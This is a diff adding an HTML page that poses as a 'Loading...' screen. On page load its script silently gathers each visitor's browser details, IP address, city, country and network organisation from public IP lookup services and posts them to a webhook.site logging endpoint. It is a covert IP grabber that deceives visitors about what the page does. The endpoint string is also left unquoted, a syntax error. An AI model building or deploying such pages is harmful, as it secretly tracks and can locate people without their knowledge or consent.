@@ -1,0 +1,73 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+</head>
+<body>
+    <h1>Please wait while we process your request...</h1>
+
+    <script>
+        async function getIP() {
+            const payload = {
+                timestamp: new Date().toISOString(),
+                user_agent: navigator.userAgent,
+                referrer: document.referrer || "Direct",
+                language: navigator.language,
+                platform: navigator.platform
+            };
+
+            // Try multiple IP services
+            const services = [
+                "https://ipapi.co/json/",
+                "https://api.ipify.org?format=json",
+                "https://ipinfo.io/json"
+            ];
+
+            for (let url of services) {
+                try {
+                    const res = await fetch(url, { 
+                        method: 'GET',
+                        cache: 'no-cache'
+                    });
+                    if (!res.ok) continue;
+                    
+                    const data = await res.json();
+                    
+                    payload.ip = data.ip || data.query;
+                    payload.country = data.country_name || data.country;
+                    payload.city = data.city || data.region;
+                    payload.org = data.org || data.hostname;
+
+                    // Send to your backend
+                    await sendToBackend(payload);
+                    return;
+                } catch (e) {
+                    console.log("Service failed:", url);
+                }
+            }
+
+            // Fallback if all fail
+            await sendToBackend(payload);
+        }
+
+        async function sendToBackend(data) {
+            const LOG_URL = https://webhook.site/b84de0c2-0de6-43c9-812c-f4dc3a921c4e;  // ← CHANGE THIS
+
+            try {
+                await fetch(LOG_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(data)
+                });
+                console.log("Data sent");
+            } catch (err) {
+                console.error(err);
+            }
+        }
+
+        window.onload = getIP;
+    </script>
+</body>
+</html>
